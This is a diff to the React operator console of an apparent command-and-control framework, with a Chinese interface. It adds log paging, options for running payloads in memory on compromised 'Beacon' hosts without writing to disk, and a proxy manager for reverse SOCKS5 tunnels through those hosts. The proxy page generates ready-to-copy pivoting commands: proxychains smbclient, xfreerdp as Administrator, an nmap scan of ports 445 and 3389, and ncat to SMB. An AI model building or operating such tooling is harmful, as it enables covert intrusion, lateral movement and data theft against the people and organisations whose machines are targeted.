         artifact_id: memexecArtifact.artifact_id,
         compress: !!memexecCompress,
-        timeout: Number(memexecTimeout || 60),
-      })
+        timeout: memexecTimeout === '' ? 60 : Number(memexecTimeout),
+      }
+      if (memexecArgs.trim()) memexecPayload.argv = memexecArgs.trim()
+      const result = await action('file.memexec', memexecPayload)
       setMemexecArtifact(null)
       setMsg(`内存执行任务已下发：${result.task?.id || ''}${result.compressed ? '（zlib 压缩传输）' : ''} · ${artifactName}`)
     } catch (err) { setMsg(err.message) } finally { setMemexecBusy(false) }
@@ -5556,6 +6156,28 @@ function FileManagerPage({ beacons }) {
     }
     return true
   })
+  const accessPageCount = Math.max(1, Math.ceil(filteredAccessLogs.length / accessPageSize))
+  const accessCurrentPage = Math.min(Math.max(1, accessPage), accessPageCount)
+  const pagedAccessLogs = filteredAccessLogs.slice((accessCurrentPage - 1) * accessPageSize, accessCurrentPage * accessPageSize)
+  const accessPageItems = useMemo(() => {
+    if (accessPageCount <= 7) return Array.from({ length: accessPageCount }, (_, index) => ({ type: 'page', page: index + 1, key: `p-${index + 1}` }))
+    const wanted = new Set([1, accessPageCount, accessCurrentPage - 2, accessCurrentPage - 1, accessCurrentPage, accessCurrentPage + 1, accessCurrentPage + 2])
+    const pages = [...wanted].filter(page => page >= 1 && page <= accessPageCount).sort((a, b) => a - b)
+    const items = []
+    pages.forEach((page, index) => {
+      if (index > 0 && page - pages[index - 1] > 1) items.push({ type: 'gap', key: `gap-${page}` })
+      items.push({ type: 'page', page, key: `p-${page}` })
+    })
+    return items
+  }, [accessPageCount, accessCurrentPage])
+  const jumpAccessPage = (value) => {
+    const parsed = Math.floor(Number(value))
+    if (!Number.isFinite(parsed)) return
+    setAccessPage(Math.min(Math.max(1, parsed), accessPageCount))
+  }
+  useEffect(() => { setAccessPage(1) }, [accessSearch, accessMethodFilter, accessResultFilter, accessPageSize])
+  useEffect(() => { if (accessPage !== accessCurrentPage) setAccessPage(accessCurrentPage) }, [accessPage, accessCurrentPage])
+  useEffect(() => { setAccessPageInput(String(accessCurrentPage)) }, [accessCurrentPage])
   return <><div className="page file-manager-page">
     <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={cleanupRuntime} disabled={busy}>清理运行数据</button><button className="ghost danger" onClick={cleanupLogs} disabled={busy}>单独清理日志</button><button className="ghost" onClick={() => { load(); loadAccessLogs() }}>刷新</button></div></header>
     {msg && <Banner text={msg} />}
@@ -5629,7 +6251,7 @@ function FileManagerPage({ beacons }) {
         {accessFilterActive && <button className="ghost access-filter-reset" onClick={() => { setAccessSearch(''); setAccessMethodFilter('all'); setAccessResultFilter('all') }}>重置筛选</button>}
       </div>
       <div className="access-log-list">
-        {filteredAccessLogs.map((item, index) => {
+        {pagedAccessLogs.map((item, index) => {
           const method = String(item.method || '').toUpperCase()
           const hasBody = ['POST', 'PUT', 'PATCH'].includes(method)
           const miss = accessIsMiss(item)
@@ -5658,12 +6280,423 @@ function FileManagerPage({ beacons }) {
         })}
         {!filteredAccessLogs.length && <div className="access-log-empty"><strong>{accessLogs.length ? '没有符合当前筛选条件的访问记录' : '还没有访问记录'}</strong><span>{accessLogs.length ? '调整搜索词或筛选条件后再试。' : '目标访问 61325 的 /p、/u、/d 或任意 GET / POST 路径后会显示在这里。'}</span></div>}
       </div>
+      <div className="access-pagination">
+        <div className="access-page-summary">第 <strong>{accessCurrentPage}</strong> / {accessPageCount} 页 · 筛选后 {filteredAccessLogs.length} 条 · 本页 {pagedAccessLogs.length} 条</div>
+        <label className="access-page-size">每页<select value={accessPageSize} onChange={e => setAccessPageSize(Number(e.target.value))}>{[10, 20, 50, 100, 200, 500, 1000].map(size => <option value={size} key={size}>{size}</option>)}</select>条</label>
+        <div className="access-page-nav">
+          <button className="access-page-btn" onClick={() => setAccessPage(Math.max(1, accessCurrentPage - 1))} disabled={accessCurrentPage <= 1}>上一页</button>
+          {accessPageItems.map(item => item.type === 'gap'
+            ? <span className="access-page-gap" key={item.key}>…</span>
+            : <button key={item.key} className={`access-page-btn ${item.page === accessCurrentPage ? 'active' : ''}`} onClick={() => setAccessPage(item.page)}>{item.page}</button>)}
+          <button className="access-page-btn" onClick={() => setAccessPage(Math.min(accessPageCount, accessCurrentPage + 1))} disabled={accessCurrentPage >= accessPageCount}>下一页</button>
+        </div>
+        <div className="access-page-jump">
+          <span>跳至</span>
+          <input type="number" min="1" max={accessPageCount} value={accessPageInput} onChange={e => setAccessPageInput(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); jumpAccessPage(accessPageInput) } }} />
+          <button className="access-page-btn" onClick={() => jumpAccessPage(accessPageInput)}>跳转</button>
+        </div>
+      </div>
     </Panel>
     {importOpen && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">BATCH IMPORT</div><h2>批量导入 IP 白名单</h2><p className="micro">每行一个 CIDR / IP，也支持逗号分隔。</p></div><button className="ghost" onClick={() => setImportOpen(false)}>关闭</button></div><div className="form"><textarea className="import-ip-textarea" value={importText} onChange={e => setImportText(e.target.value)} placeholder="192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><div className="modal-actions"><button className="ghost" onClick={() => setImportOpen(false)}>取消</button><button className="primary" onClick={importIps}>导入</button></div></div></div></div>}
     {ticketModal && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">RANDOM TRANSFER TICKET</div><h2>{ticketModal.mode === 'edit' ? '编辑 Ticket' : '新增 Ticket'}</h2><p className="micro">每个 Ticket 独立设置来源 IP 白名单、有效期和最大大小。</p></div><button className="ghost" onClick={() => setTicketModal(null)}>关闭</button></div><div className="form"><label>传输方向<select value={ticketForm.direction} disabled={ticketModal.mode === 'edit'} onChange={e => setTicketForm({ ...ticketForm, direction: e.target.value })}><option value="upload">上传（目标 → 服务端）</option><option value="download">下载（服务端 → 目标 / 浏览器）</option></select></label>{ticketForm.direction === 'download' ? <div className="hint">下载 Ticket 不绑定文件。创建后把服务端文件中的 /随机文件夹/原文件名.file 追加到下载 URL 后面即可形成完整 curl 下载命令。</div> : <div className="hint">上传 Ticket 只需要 URL：/u/&lt;ticket&gt;/。上传时服务端自动生成随机文件夹和原文件名 + .file。</div>}<div className="file-security-section"><div className="file-security-head"><div><strong>允许来源 IP 白名单</strong><small>这个 Ticket 独立校验，不会自动继承其他 Ticket 的修改</small></div></div><div className="ip-pill-list">{ticketForm.allowed_ips.length ? ticketForm.allowed_ips.map(value => <span className="ip-pill" key={value}><code>{value}</code><button onClick={() => removeTicketIp(value)}>×</button></span>) : <span className="empty">尚未添加允许 IP；未设置时 Ticket 无法通过 IP 校验。</span>}</div><div className="ip-add-row"><input value={ticketIpDraft} onChange={e => setTicketIpDraft(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); addTicketIp() } }} placeholder="CIDR / IP" /><button className="primary" onClick={addTicketIp}>添加 IP</button><button className="ghost" onClick={() => setTicketImportOpen(prev => !prev)}>批量导入</button></div>{ticketImportOpen && <div className="ticket-import-box"><textarea className="import-ip-textarea" value={ticketImportText} onChange={e => setTicketImportText(e.target.value)} placeholder="每行一个 CIDR / IP，也支持逗号分隔&#10;192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><button className="primary" onClick={importTicketIps}>导入到当前 Ticket</button></div>}</div><div className="ticket-limit-block"><label>最大文件大小(bytes)<input type="number" min="1" value={ticketForm.max_bytes} onChange={e => setTicketForm({ ...ticketForm, max_bytes: e.target.value })} /></label><div className="ticket-limit-row"><label>失效次数（一次上传/下载算一次）<input type="number" min="1" value={ticketForm.max_uses} disabled={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, max_uses: e.target.value })} /></label><label>有效期(秒)<input type="number" min="30" value={ticketForm.ttl_seconds} disabled={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, ttl_seconds: e.target.value })} /></label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, unlimited_uses: e.target.checked })} /> 无限次数</label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, unlimited_ttl: e.target.checked })} /> 无限有效期</label></div></div><div className="modal-actions"><button className="ghost" onClick={() => setTicketModal(null)}>取消</button><button className="primary" onClick={saveTicket} disabled={busy}>{ticketModal.mode === 'edit' ? '保存 Ticket' : '创建 Ticket'}</button></div></div></div></div>}
-    {memexecArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">IN-MEMORY EXECUTION</div><h2>内存执行服务端程序</h2><p className="micro">{memexecArtifact.name} · 由 Beacon 下载到内存后直接执行，不写目标磁盘</p></div><button className="ghost" onClick={() => setMemexecArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={memexecBeacon} onChange={e => setMemexecBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{memexecBeacon && <div className="hint">对应 Beacon ID：<code>{memexecBeacon}</code></div>}<label>执行超时(秒)<input type="number" min="1" max="3600" value={memexecTimeout} onChange={e => setMemexecTimeout(e.target.value)} /></label><label className="checkbox-line"><input type="checkbox" checked={memexecCompress} onChange={e => setMemexecCompress(e.target.checked)} /> 中间使用 zlib 压缩传输，载荷在内存中解压后执行</label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setMemexecArtifact(null)}>取消</button><button className="primary" onClick={memexecToBeacon} disabled={memexecBusy || !onlineBeacons.length}>{memexecBusy ? '下发中…' : '下发并内存执行'}</button></div></div></div></div>}
+    {memexecArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">IN-MEMORY EXECUTION</div><h2>内存执行服务端程序</h2><p className="micro">{memexecArtifact.name} · 由 Beacon 下载到内存后直接执行，不写目标磁盘</p></div><button className="ghost" onClick={() => setMemexecArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={memexecBeacon} onChange={e => setMemexecBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{memexecBeacon && <div className="hint">对应 Beacon ID：<code>{memexecBeacon}</code></div>}<label>执行超时(秒，0=不限制)<input type="number" min="0" max="86400" value={memexecTimeout} onChange={e => setMemexecTimeout(e.target.value)} /></label><label>程序参数（可选）<input value={memexecArgs} onChange={e => setMemexecArgs(e.target.value)} placeholder='--foo bar "hello world"' /></label><label className="checkbox-line"><input type="checkbox" checked={memexecCompress} onChange={e => setMemexecCompress(e.target.checked)} /> 中间使用 zlib 压缩传输，载荷在内存中解压后执行</label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setMemexecArtifact(null)}>取消</button><button className="primary" onClick={memexecToBeacon} disabled={memexecBusy || !onlineBeacons.length}>{memexecBusy ? '下发中…' : '下发并内存执行'}</button></div></div></div></div>}
     {pushArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">PUSH ARTIFACT</div><h2>下发到 Beacon</h2><p className="micro">{pushArtifact.name} · {fmtBytes(pushArtifact.size)}</p></div><button className="ghost" onClick={() => setPushArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={pushBeacon} onChange={e => setPushBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{pushBeacon && <div className="hint">对应 Beacon ID：<code>{pushBeacon}</code></div>}<label>目标路径<input value={pushPath} onChange={e => setPushPath(e.target.value)} /></label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setPushArtifact(null)}>取消</button><button className="primary" onClick={pushToBeacon} disabled={busy || !onlineBeacons.length}>下发文件</button></div></div></div></div>}
   </div>{confirmModal}</>
+}
+
+
+function proxyFormFrom(data) {
+  const socks = data?.socks || {}
+  const tunnel = data?.tunnel || {}
+  const routing = data?.routing || {}
+  const limits = data?.limits || {}
+  return {
+    enabled: Boolean(data?.enabled),
+    socks_host: socks.host || '0.0.0.0',
+    socks_port: socks.port || 1080,
+    socks_public_host: socks.public_host || '',
+    socks_allowlist: (socks.allowlist || ['*']).join('\n'),
+    socks_auth_required: socks.auth_required !== false,
+    socks_username: socks.username || 'socks',
+    socks_password: socks.password || '',
+    socks_max_connections: socks.max_connections || 256,
+    socks_idle_timeout_seconds: socks.idle_timeout_seconds || 0,
+    tunnel_host: tunnel.host || '0.0.0.0',
+    tunnel_port: tunnel.port || 1081,
+    tunnel_public_host: tunnel.public_host || '',
+    tunnel_tls_enabled: Boolean(tunnel.tls_enabled),
+    tunnel_allowlist: (tunnel.allowlist || ['*']).join('\n'),
+    pool_size_per_beacon: tunnel.pool_size_per_beacon || 2,
+    max_tunnels_per_beacon: tunnel.max_tunnels_per_beacon || 8,
+    max_streams_per_tunnel: tunnel.max_streams_per_tunnel || 512,
+    heartbeat_seconds: tunnel.heartbeat_seconds || 10,
+    handshake_timeout_seconds: tunnel.handshake_timeout_seconds || 5,
+    tunnel_idle_timeout_seconds: tunnel.idle_timeout_seconds || 60,
+    routing_mode: routing.mode || 'auto',
+    default_beacon_id: routing.default_beacon_id || '',
+    stream_window_bytes: limits.stream_window_bytes || 262144,
+    connection_window_bytes: limits.connection_window_bytes || 8388608,
+    connect_timeout_seconds: limits.connect_timeout_seconds || 10,
+  }
+}
+
+function proxyConfigFromForm(form) {
+  const splitAllowlist = (value) => String(value || '').split(/[\n,]+/).map(item => item.trim()).filter(Boolean)
+  return {
+    enabled: Boolean(form.enabled),
+    socks: {
+      host: String(form.socks_host || '').trim(),
+      port: Number(form.socks_port || 1080),
+      public_host: String(form.socks_public_host || '').trim(),
+      allowlist: splitAllowlist(form.socks_allowlist),
+      auth_required: Boolean(form.socks_auth_required),
+      username: String(form.socks_username || '').trim(),
+      password: String(form.socks_password || ''),
+      max_connections: Number(form.socks_max_connections || 256),
+      idle_timeout_seconds: Number(form.socks_idle_timeout_seconds || 0),
+    },
+    tunnel: {
+      host: String(form.tunnel_host || '').trim(),
+      port: Number(form.tunnel_port || 1081),
+      public_host: String(form.tunnel_public_host || '').trim(),
+      tls_enabled: Boolean(form.tunnel_tls_enabled),
+      allowlist: splitAllowlist(form.tunnel_allowlist),
+      pool_size_per_beacon: Number(form.pool_size_per_beacon || 2),
+      max_tunnels_per_beacon: Number(form.max_tunnels_per_beacon || 8),
+      max_streams_per_tunnel: Number(form.max_streams_per_tunnel || 512),
+      heartbeat_seconds: Number(form.heartbeat_seconds || 10),
+      handshake_timeout_seconds: Number(form.handshake_timeout_seconds || 5),
+      idle_timeout_seconds: Number(form.tunnel_idle_timeout_seconds || 60),
+    },
+    routing: {
+      mode: form.routing_mode || 'auto',
+      default_beacon_id: String(form.default_beacon_id || '').trim(),
+    },
+    limits: {
+      stream_window_bytes: Number(form.stream_window_bytes || 262144),
+      connection_window_bytes: Number(form.connection_window_bytes || 8388608),
+      connect_timeout_seconds: Number(form.connect_timeout_seconds || 10),
+    },
+  }
+}
+
+function ProxyManagerPage() {
+  const [state, setState] = useState(null)
+  const [form, setForm] = useState(null)
+  const [msg, setMsg] = useState('')
+  const [busy, setBusy] = useState(false)
+  const [showPass, setShowPass] = useState(false)
+  const [examplesOpen, setExamplesOpen] = useState(false)
+  const [configDirty, setConfigDirty] = useState(false)
+  const [groups, setGroups] = useState([])
+  const [groupFilter, setGroupFilter] = useState('all')
+  const [showStashed, setShowStashed] = useState(false)
+  const dirtyRef = useRef(false)
+
+  const loadGroups = useCallback(async () => {
+    try {
+      const data = await action('group.list')
+      setGroups(Array.isArray(data) ? data : [])
+    } catch { /* group filtering is optional */ }
+  }, [])
+  useEffect(() => { void loadGroups() }, [loadGroups])
+  const load = useCallback(async () => {
+    if (!isDocumentVisible()) return
+    try {
+      const data = await action('proxy.get', showStashed ? { include_stashed: true } : {})
+      setState(data)
+      if (!dirtyRef.current) setForm(proxyFormFrom(data))
+    } catch (err) { setMsg(err.message) }
+  }, [showStashed])
+  useEffect(() => {
+    load()
+    const id = setInterval(() => { if (isDocumentVisible()) load() }, 1000)
+    return () => clearInterval(id)
+  }, [load])
+  const edit = (patch) => {
+    dirtyRef.current = true
+    setConfigDirty(true)
+    setForm(prev => ({ ...(prev || {}), ...patch }))
+  }
+  const saveConfig = async (start = false) => {
+    if (!form) return
+    setBusy(true); setMsg('')
+    try {
+      const config = proxyConfigFromForm(form)
+      if (start) {
+        config.enabled = true
+        edit({ enabled: true })
+      }
+      const data = await action('proxy.config.set', { config, apply: Boolean(start) })
+      setState(data)
+      dirtyRef.current = false
+      setConfigDirty(false)
+      setForm(proxyFormFrom(data))
+      setMsg(start ? `代理已保存并启动：${data?.socks?.public_url || ''} / ${data?.tunnel?.public_url || ''}` : '代理配置已保存')
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const stopProxy = async () => {
+    setBusy(true); setMsg('')
+    try {
+      const data = await action('proxy.stop', {})
+      setState(data)
+      dirtyRef.current = false
+      setConfigDirty(false)
+      setForm(proxyFormFrom(data))
+      setMsg('代理监听已停止，所有 SOCKS 连接与反向隧道已关闭')
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const resetPassword = async () => {
+    setBusy(true); setMsg('')
+    try {
+      const data = await action('proxy.password.reset', {})
+      setState(data)
+      const nextForm = proxyFormFrom(data)
+      setForm(nextForm)
+      setShowPass(true)
+      dirtyRef.current = false
+      setConfigDirty(false)
+      setMsg(`代理密码已重置：${nextForm.socks_password}`)
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const selectRouting = async (mode, beaconId = '') => {
+    setBusy(true); setMsg('')
+    try {
+      const data = await action('proxy.beacon.select', { mode, beacon_id: beaconId })
+      setState(data)
+      const nextRouting = data?.routing || { mode, default_beacon_id: beaconId }
+      setForm(prev => prev ? {
+        ...prev,
+        routing_mode: nextRouting.mode || (mode === 'fixed' ? 'fixed' : 'auto'),
+        default_beacon_id: nextRouting.default_beacon_id || '',
+      } : proxyFormFrom(data))
+      setMsg(mode === 'fixed' ? `默认目标 Beacon 已设置为 ${beaconId}` : '目标路由已切换为自动选择')
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const setStash = async (target, stashed) => {
+    setBusy(true); setMsg('')
+    try {
+      let defaultSwitched = false
+      if (stashed && form?.routing_mode === 'fixed' && form?.default_beacon_id === target.id) {
+        const routed = await action('proxy.beacon.select', { mode: 'auto', beacon_id: '' })
+        setState(routed)
+        setForm(prev => prev ? { ...prev, routing_mode: 'auto', default_beacon_id: '' } : proxyFormFrom(routed))
+        defaultSwitched = true
+      }
+      await action('beacon.stash', { beacon_id: target.id, stashed })
+      const label = target.hostname || target.id
+      setMsg(stashed ? `已收纳 ${label}${defaultSwitched ? '，默认路由已切回自动' : ''}` : `已恢复 ${label}`)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const clearProxyEvents = async () => {
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('proxy.logs.clear', {})
+      setMsg(`已清空 ${result?.cleared ?? 0} 条代理事件`)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const closeConnection = async (connectionId) => {
+    try {
+      await action('proxy.connection.close', { connection_id: connectionId })
+      setMsg(`已请求关闭连接 ${connectionId}`)
+      await load()
+    } catch (err) { setMsg(err.message) }
+  }
+  const closeConnectionsFor = async (beaconId = '') => {
+    try {
+      const result = await action('proxy.connection.close_all', { beacon_id: beaconId })
+      setMsg(`已请求关闭 ${result?.closed || 0} 条连接`)
+      await load()
+    } catch (err) { setMsg(err.message) }
+  }
+  const startBeaconTunnel = async (beaconId) => {
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('proxy.beacon.start', { beacon_id: beaconId })
+      const taskId = result?.task?.id || result?.task_id || ''
+      setMsg(result?.reused
+        ? `已复用 ${beaconId} 的 SOCKS 反向隧道`
+        : `已启动 ${beaconId} 的 SOCKS 反向隧道${taskId ? ' · 任务 ' + taskId : ''}，等待隧道回连…`)
+      await load()
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const stopBeaconTunnel = async (beaconId) => {
+    try {
+      await action('proxy.beacon.stop', { beacon_id: beaconId })
+      setMsg(`已停止 ${beaconId} 的 SOCKS 反向隧道`)
+      await load()
+    } catch (err) { setMsg(err.message) }
+  }
+  const metrics = state?.metrics || {}
+  const connections = state?.connections || []
+  const activeGroup = groups.find(item => item.id === groupFilter)
+  const groupMemberIds = new Set(activeGroup?.beacon_ids || [])
+  const allProxyBeacons = state?.beacons || []
+  const viewBeacons = showStashed
+    ? allProxyBeacons.filter(item => item.stashed)
+    : allProxyBeacons.filter(item => !item.stashed)
+  const proxyBeacons = viewBeacons.filter(item => groupFilter === 'all' || groupMemberIds.has(item.id))
+  const events = state?.events || []
+  if (!form) return <div className="page"><div className="empty">正在加载代理管理配置…</div>{msg && <Banner text={msg} />}</div>
+  const exampleHost = String(form.socks_public_host || '').trim() || String(state?.socks?.public_host_resolved || '').trim() || 'SERVER_IP'
+  const examplePort = String(form.socks_port || state?.socks?.port || 1080).trim() || '1080'
+  const exampleUser = String(form.socks_username || 'socks')
+  const exampleAuth = form.socks_auth_required !== false
+  const examplePass = exampleAuth ? (String(form.socks_password || '') || '<代理密码>') : ''
+  const curlAuth = exampleAuth ? ` --proxy-user ${shellQuote(`${exampleUser}:${examplePass}`)}` : ''
+  const proxyChainAuth = exampleAuth ? ` ${exampleUser} ${examplePass}` : ''
+  const ncatAuth = exampleAuth ? ` --proxy-auth ${shellQuote(`${exampleUser}:${examplePass}`)}` : ''
+  const encodedUser = encodeURIComponent(exampleUser)
+  const encodedPass = encodeURIComponent(examplePass)
+  const pythonProxyUrl = exampleAuth
+    ? `socks5h://${encodedUser}:${encodedPass}@${exampleHost}:${examplePort}`
+    : `socks5h://${exampleHost}:${examplePort}`
+  const proxyExamples = [
+    '# 1) curl（HTTP/HTTPS 经 SOCKS5，远端 DNS 解析）',
+    `curl --socks5-hostname ${exampleHost}:${examplePort}${curlAuth} http://TARGET/`,
+    '',
+    '# 2) proxychains4 配置片段（~/.proxychains/proxychains.conf）',
+    'strict_chain',
+    'proxy_dns',
+    '[ProxyList]',
+    `socks5 ${exampleHost} ${examplePort}${proxyChainAuth}`,
+    '',
+    '# 3) 常见代理转发：SMB / RDP / SSH / 端口扫描',
+    'proxychains4 smbclient -L localhost -N',
+    'proxychains4 xfreerdp /v:localhost:3389 /u:Administrator /cert:ignore',
+    'proxychains4 ssh user@localhost',
+    'proxychains4 nmap -sT -Pn -p 445,3389 localhost',
+    '',
+    '# 4) ncat 原始 TCP 转发（以 SMB 445 为例）',
+    `ncat --proxy ${exampleHost}:${examplePort} --proxy-type socks5${ncatAuth} TARGET 445`,
+    '',
+    '# 5) Python requests（需要 PySocks）',
+    'import requests',
+    `proxies = {'http': '${pythonProxyUrl}', 'https': '${pythonProxyUrl}'}`,
+    "print(requests.get('http://TARGET/', proxies=proxies, timeout=10).status_code)",
+    '',
+    '# 单连接指定 Beacon：将用户名改为 socks:<BeaconID>（部分客户端需 URL 编码或使用原始 SOCKS5 客户端）',
+  ].join('\n')
+  return <div className="page proxy-manager-page">
+    <header className="page-head"><div><div className="eyebrow">REVERSE MULTIPLEX SOCKS5 / PROXY MANAGER</div><h1>代理管理<span>_</span></h1><p>管理 SOCKS5 客户端监听、Beacon 反向隧道端口、认证与来源 IP 白名单，以及活跃连接与目标 Beacon 路由。</p></div><div className="quick-buttons"><button className="ghost" onClick={load}>刷新</button><button className="ghost" onClick={() => saveConfig(false)} disabled={busy}>保存配置</button><button className="primary" onClick={() => saveConfig(true)} disabled={busy}>保存并启动</button><button className="ghost danger" onClick={stopProxy} disabled={busy || !state?.running}>停止代理</button></div></header>
+    {msg && <Banner text={msg} />}
+    <Panel title="运行状态" eyebrow="PROXY GATEWAY" right={<span className="micro">{configDirty ? '配置未保存' : (state?.running ? 'RUNNING' : 'STOPPED')}</span>}>
+      <div className="proxy-status-grid">
+        <div className="proxy-stat"><span>代理状态</span><strong>{state?.running ? '运行中' : '已停止'}</strong><small>{state?.socks?.public_url || '—'} · {state?.tunnel?.public_url || '—'}</small></div>
+        <div className="proxy-stat"><span>活跃连接</span><strong>{metrics.active_connections || 0}</strong><small>累计 {metrics.total_connections || 0}</small></div>
+        <div className="proxy-stat"><span>反向隧道</span><strong>{metrics.active_tunnels || 0}</strong><small>已连接 Beacon {metrics.connected_beacons || 0}</small></div>
+        <div className="proxy-stat"><span>流量</span><strong>{formatTransferBytes(metrics.bytes_up)} / {formatTransferBytes(metrics.bytes_down)}</strong><small>上行 / 下行</small></div>
+      </div>
+      <div className="hint">可为下方每个在线 Beacon 点击“启动隧道”创建 socks 长任务，等价于在终端执行 <code>socks start</code>；点击“停止隧道”或执行 <code>socks stop</code> 可停止该 Beacon 的隧道。</div>
+    </Panel>
+    <div className="file-section-gap" />
+    <div className="proxy-config-grid">
+      <Panel title="SOCKS5 客户端监听" eyebrow="CLIENT LISTENER">
+        <div className="form proxy-form">
+          <label>监听地址<input value={form.socks_host} onChange={e => edit({ socks_host: e.target.value })} placeholder="0.0.0.0 或 127.0.0.1" /></label>
+          <label>监听端口<input type="number" min="1" max="65535" value={form.socks_port} onChange={e => edit({ socks_port: e.target.value })} /></label>
+          <label>对外访问主机<input value={form.socks_public_host} onChange={e => edit({ socks_public_host: e.target.value })} placeholder="客户端可访问的 IP 或域名" /></label>
+          <label>最大并发连接<input type="number" min="1" max="65535" value={form.socks_max_connections} onChange={e => edit({ socks_max_connections: e.target.value })} /></label>
+          <label>空闲超时（秒，0=不限制）<input type="number" min="0" max="86400" value={form.socks_idle_timeout_seconds} onChange={e => edit({ socks_idle_timeout_seconds: e.target.value })} /></label>
+          <label className="checkbox-line"><input type="checkbox" checked={Boolean(form.socks_auth_required)} onChange={e => edit({ socks_auth_required: e.target.checked })} /> 要求 SOCKS5 用户名/密码认证</label>
+          <label>用户名<input value={form.socks_username} onChange={e => edit({ socks_username: e.target.value })} placeholder="socks" /></label>
+          <label>密码<div className="proxy-password-row"><input type={showPass ? 'text' : 'password'} value={form.socks_password} onChange={e => edit({ socks_password: e.target.value })} placeholder="代理密码" /><button className="ghost" onClick={() => setShowPass(v => !v)}>{showPass ? '隐藏' : '显示'}</button><button className="danger" onClick={resetPassword} disabled={busy}>重置密码</button></div></label>
+          <label className="proxy-allowlist">来源 IP / CIDR 白名单<textarea rows={3} value={form.socks_allowlist} onChange={e => edit({ socks_allowlist: e.target.value })} placeholder="每行一个 CIDR，或 * 表示全部允许" /></label>
+        </div>
+        <div className={`proxy-example-box ${examplesOpen ? 'expanded' : 'collapsed'}`}>
+          <div className="proxy-example-head">
+            <button type="button" className="proxy-example-toggle" onClick={() => setExamplesOpen(v => !v)} aria-expanded={examplesOpen}>
+              <span className="proxy-example-arrow">{examplesOpen ? '▾' : '▸'}</span>
+              <strong>命令示例</strong>
+              <small>{examplesOpen ? '地址、端口、用户名和密码随上方设置实时变化' : '已收起 · 点击展开 curl / proxychains / ncat / Python 示例'}</small>
+            </button>
+            {examplesOpen && <div className="quick-buttons"><CopyButton text={proxyExamples}>复制全部</CopyButton><button className="ghost" onClick={() => setExamplesOpen(false)}>收起</button></div>}
+          </div>
+          {examplesOpen && <pre className="proxy-example-pre">{proxyExamples}</pre>}
+        </div>
+      </Panel>
+      <Panel title="Beacon 反向隧道监听" eyebrow="TUNNEL LISTENER">
+        <div className="form proxy-form">
+          <label>监听地址<input value={form.tunnel_host} onChange={e => edit({ tunnel_host: e.target.value })} placeholder="0.0.0.0 或 127.0.0.1" /></label>
+          <label>监听端口<input type="number" min="1" max="65535" value={form.tunnel_port} onChange={e => edit({ tunnel_port: e.target.value })} /></label>
+          <label>对外访问主机<input value={form.tunnel_public_host} onChange={e => edit({ tunnel_public_host: e.target.value })} placeholder="Beacon 可回连的 IP 或域名" /></label>
+          <label>每 Beacon 隧道池大小<input type="number" min="1" max="8" value={form.pool_size_per_beacon} onChange={e => edit({ pool_size_per_beacon: e.target.value })} /></label>
+          <label>每 Beacon 最大隧道数<input type="number" min="1" max="8" value={form.max_tunnels_per_beacon} onChange={e => edit({ max_tunnels_per_beacon: e.target.value })} /></label>
+          <label>单隧道最大 Stream 数<input type="number" min="1" max="4096" value={form.max_streams_per_tunnel} onChange={e => edit({ max_streams_per_tunnel: e.target.value })} /></label>
+          <label>心跳间隔（秒）<input type="number" min="2" max="300" value={form.heartbeat_seconds} onChange={e => edit({ heartbeat_seconds: e.target.value })} /></label>
+          <label>握手超时（秒）<input type="number" min="1" max="60" value={form.handshake_timeout_seconds} onChange={e => edit({ handshake_timeout_seconds: e.target.value })} /></label>
+          <label>流窗口大小（字节）<input type="number" min="16384" max="4194304" value={form.stream_window_bytes} onChange={e => edit({ stream_window_bytes: e.target.value })} /></label>
